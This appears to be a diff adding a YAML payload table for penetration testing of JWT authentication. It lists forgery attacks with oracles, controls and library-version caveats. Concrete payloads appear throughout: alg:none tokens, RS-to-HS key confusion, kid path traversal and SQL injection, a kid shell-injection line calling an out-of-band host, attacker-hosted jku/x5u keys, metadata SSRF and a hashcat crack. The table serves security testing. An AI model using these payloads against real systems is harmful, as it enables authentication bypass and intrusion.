@@ -1,0 +1,141 @@
+# JWT forgery rungs, each with the library behaviour that decides whether it is live (recipe authentication_jwt, stage `ladder`).
+#
+# Rung order is cost: alg:none is one request, RS-to-HS needs a public key you
+# already have, kid tampering needs the kid to reach a lookup, jku/x5u/jwk need
+# the verifier to fetch or trust key material. Most of these are dead in every
+# maintained library, so the value of the table is knowing which ones to skip.
+#
+# Checked 2026-11-27.
+table: payloads/jwt_forgery_ladders
+class: authentication_jwt
+kind: ladder
+checked: "2026-11-27"
+note: >-
+  The four-probe differential is the only admissible proof: baseline token 200,
+  anonymous 401, junk-signature 401, forged token 200 with the elevated claim.
+  Without the junk-signature control a 200 on the forged token may just be a
+  public route. And alg:none / RS-to-HS are dead in PyJWT 2.x and
+  node-jsonwebtoken 9.x by default - a clean result there is the default, not a
+  hardened target.
+source: "https://www.rfc-editor.org/rfc/rfc8725.html (s2.1, s3.1, s3.10); https://github.com/auth0/node-jsonwebtoken (algorithms default by key type; v9 migration); https://pyjwt.readthedocs.io/en/stable/changelog.html (v2.0.0 explicit algorithms, v2.13/v2.14 key-confusion hardening); https://nvd.nist.gov/vuln/detail/CVE-2015-9235"
+rows:
+  - id: none-plain
+    when: "custom_verifier == suspected"
+    do: "header {\"alg\":\"none\",\"typ\":\"JWT\"} with the elevated payload and an empty signature: eyJhbGciOiJub25lIn0.<payload>."
+    oracle: "200 with the protected body and the elevated claim honoured"
+    control: "the junk-signature token (a valid-looking but wrong signature) returns 401, proving the route requires a token and the 200 above is acceptance"
+    proves: "alg:none acceptance; dead in node-jsonwebtoken and PyJWT unless the caller explicitly allowed 'none'"
+    source: "https://www.rfc-editor.org/rfc/rfc8725.html s2.1, s3.2"
+    checked: "2026-11-27"
+  - id: none-case-variants
+    when: "custom_verifier == suspected"
+    do: "repeat with \"none\", \"None\", \"NONE\", \"noNe\", and with the signature segment omitted vs present-but-empty"
+    oracle: "any variant returns 200 with the elevated claim; record which casing was accepted"
+    control: "the plain \"none\" variant already returned 401, and one casing returns 200 - that difference identifies a string-compare bug"
+    proves: "the filter compares against a fixed literal rather than normalizing; the accepted casing is the finding's detail"
+    source: "https://www.rfc-editor.org/rfc/rfc8725.html s2.1"
+    checked: "2026-11-27"
+  - id: rs-to-hs-confusion
+    when: "alg_family == rs256 and public_key_known == true"
+    do: "build an HS256 token using the PEM public key string (or the jwks 'n'/'e' material) as the HMAC secret, claims elevated"
+    oracle: "200 with the elevated claim, while the unmodified RS256 token also returns 200"
+    control: "the same HS256 token signed with a different secret returns 401, proving the acceptance is the key confusion and not HS256 being trusted blindly"
+    proves: "the verifier dispatched on the header alg and treated the public key as a shared secret"
+    source: "https://www.rfc-editor.org/rfc/rfc8725.html s2.1 (CVE-2015-9235)"
+    checked: "2026-11-27"
+  - id: rs-to-hs-library-dead
+    when: "library in [pyjwt>=2.4, node-jsonwebtoken>=9]"
+    do: "the same HS256-with-public-key token against a verifier running PyJWT 2.4+ or node-jsonwebtoken 9+"
+    oracle: "401 invalid signature or 'The specified alg value is not allowed' - the confusion does not fire"
+    control: "the same builder against a deliberately older verifier returns 200, proving the payload is well formed and the library is the difference"
+    proves: "DEAD by default: node-jsonwebtoken derives the allowed set from key type; PyJWT 2.4 blocked public-key-as-HMAC and 2.14 hardened JWK/PEM/DER inputs"
+    source: "https://github.com/auth0/node-jsonwebtoken (algorithms default: rsa key gives RS256/384/512 only); https://pyjwt.readthedocs.io/en/stable/changelog.html (v2.4.0 CVE-2022-29217, v2.14.0)"
+    checked: "2026-11-27"
+  - id: kid-path-traversal
+    when: "header_has == kid"
+    do: "kid=../../../../dev/null with an HS256 signature computed over the empty string, claims elevated"
+    oracle: "200 with the elevated claim - the verifier read /dev/null as the key file"
+    control: "kid=nonexistent-key-1 returns 401, proving a lookup happened and the path form is what changed its result"
+    proves: "kid interpolated into a filesystem path; the empty-string key is the classic consequence"
+    source: "https://www.rfc-editor.org/rfc/rfc8725.html s3.10"
+    checked: "2026-11-27"
+  - id: kid-sql-injection
+    when: "header_has == kid"
+    do: "kid=key1' UNION SELECT 'metis-secret'-- - signed HS256 with the secret metis-secret"
+    oracle: "200 with the elevated claim, or a 500 whose body carries a SQL error fragment naming the kid value"
+    control: "kid=key1 signed with the legitimate secret returns 200, proving the kid reaches the same lookup and the difference is the injected value"
+    proves: "kid reaches a SQL string; RFC 8725 names SQL/LDAP injection through kid explicitly"
+    source: "https://www.rfc-editor.org/rfc/rfc8725.html s3.10"
+    checked: "2026-11-27"
+  - id: kid-command-injection
+    when: "header_has == kid and verifier_spawns == suspected"
+    do: "kid=|nslookup <token>.oast.example signed HS256 with an empty key"
+    oracle: "a DNS lookup at the listener, proving the kid reached a shell"
+    control: "kid=key1 produces no lookup, proving the lookup path is not reached by an ordinary kid"
+    proves: "kid to shell; rare, but the row costs one request once kid is confirmed consumed"
+    source: "https://www.rfc-editor.org/rfc/rfc8725.html s3.10 (kid as an injection vector)"
+    checked: "2026-11-27"
+  - id: jku-attacker-jwks
+    when: "header_has == jku"
+    do: "publish https://<your-host>/jwks.json with your RSA public key, set jku to it, sign with your private key, replay"
+    oracle: "200 with the elevated claim, and your host's log shows the verifier's GET of jwks.json"
+    control: "the same token with jku pointing at a host you do not control returns 401, proving the fetch is what supplied the key"
+    proves: "the verifier trusts a key set from a URL in the token - full forgery with no secret recovered"
+    source: "https://www.rfc-editor.org/rfc/rfc8725.html s3.10"
+    checked: "2026-11-27"
+  - id: jku-ssrf-only
+    when: "header_has == jku"
+    do: "jku=http://169.254.169.254/latest/meta-data/ and jku=http://127.0.0.1:<port>/jwks.json"
+    oracle: "the verifier's error or timing shows it fetched internally, or the response body contains an internal service's error page"
+    control: "jku=https://<your-host>/jwks.json produces a fetch at your listener, proving the verifier dereferences jku at all"
+    proves: "SSRF from the verifier; a fetch without a valid key is still a finding about egress, not about forgery"
+    source: "https://www.rfc-editor.org/rfc/rfc8725.html s3.10 (jku SSRF)"
+    checked: "2026-11-27"
+  - id: jwk-embedded-key
+    when: "header_has == jwk"
+    do: "embed your own RSA public key as the jwk header, sign with its private half, replay"
+    oracle: "200 with the elevated claim"
+    control: "the same claims signed with the server's real key return 200, proving the claims pass validation and the difference is the key source"
+    proves: "the verifier used key material supplied by the token itself"
+    source: "https://www.rfc-editor.org/rfc/rfc8725.html s3.10"
+    checked: "2026-11-27"
+  - id: x5u-attacker-cert
+    when: "header_has == x5u"
+    do: "host a self-signed certificate at https://<your-host>/cert.pem, set x5u to it, sign with the matching private key"
+    oracle: "200 with the elevated claim, plus a GET of cert.pem at your host"
+    control: "x5u pointing at a nonexistent path returns 401 with a fetch error, proving the fetch is attempted"
+    proves: "certificate-chain trust from a URL in the token; the sibling of jku"
+    source: "https://www.rfc-editor.org/rfc/rfc8725.html s3.10"
+    checked: "2026-11-27"
+  - id: jwk-json-as-hmac-secret
+    when: "alg_family == symmetric and library == pyjwt and version < 2.13"
+    do: "pass the entire JWKS JSON document as the HMAC secret to a verifier that loads keys from JWK"
+    oracle: "200 with the elevated claim - the verifier treated a JSON key document as an HMAC secret"
+    control: "the same document against PyJWT 2.13+ raises InvalidKeyError, proving the version boundary"
+    proves: "GHSA-xgmm-8j9v-c9wx closed this at 2.13.0; it is a 2026 finding only on an older PyJWT"
+    source: "https://pyjwt.readthedocs.io/en/stable/changelog.html (v2.13.0 Security: reject JWK JSON documents as raw HMAC secrets)"
+    checked: "2026-11-27"
+  - id: jwt-alg-allowlist-bypass-via-jwk
+    when: "library == pyjwt and version < 2.13"
+    do: "decode with a PyJWK/PyJWKClient key and algorithms=['RS256'] while the token header says HS256"
+    oracle: "200 with the elevated claim - the caller allowlist was bypassed through the JWK's own algorithm"
+    control: "PyJWT 2.13+ binds the header alg to PyJWK.algorithm_name and rejects the same token"
+    proves: "GHSA-jq35-7prp-9v3f; the allowlist is only as strong as the key object it is paired with"
+    source: "https://pyjwt.readthedocs.io/en/stable/changelog.html (v2.13.0 Security: bind JWT header alg to PyJWK.algorithm_name)"
+    checked: "2026-11-27"
+  - id: weak-hmac-secret-crack
+    when: "alg_family == symmetric"
+    do: "hashcat -m 16500 -a 0 token.txt rockyou.txt, wall-clock capped at 60 s"
+    oracle: "hashcat recovers the secret; then sign an admin token with it and get 200 on an admin route"
+    control: "the recovered secret re-signs the original claims and the server accepts them, proving the secret is the key rather than a collision"
+    proves: "offline crack of a human-memorable HMAC key; the impact is forged arbitrary subjects"
+    source: "https://www.rfc-editor.org/rfc/rfc8725.html s2.2"
+    checked: "2026-11-27"
+  - id: four-probe-gate
+    when: "any"
+    do: "for whichever rung fired, send the four-probe set on one protected route: baseline token, no token, junk-signature token, forged token"
+    oracle: "200 / 401 / 401 / 200-with-elevated-claim - the fourth 200 is only proof because the third is a 401"
+    control: "the junk-signature probe is the control: it proves the route validates signatures, so a 200 on the forged token is acceptance"
+    proves: "the class gate; without it a public route's 200 is misread as forgery"
+    source: "https://www.rfc-editor.org/rfc/rfc8725.html s3.1"
+    checked: "2026-11-27"
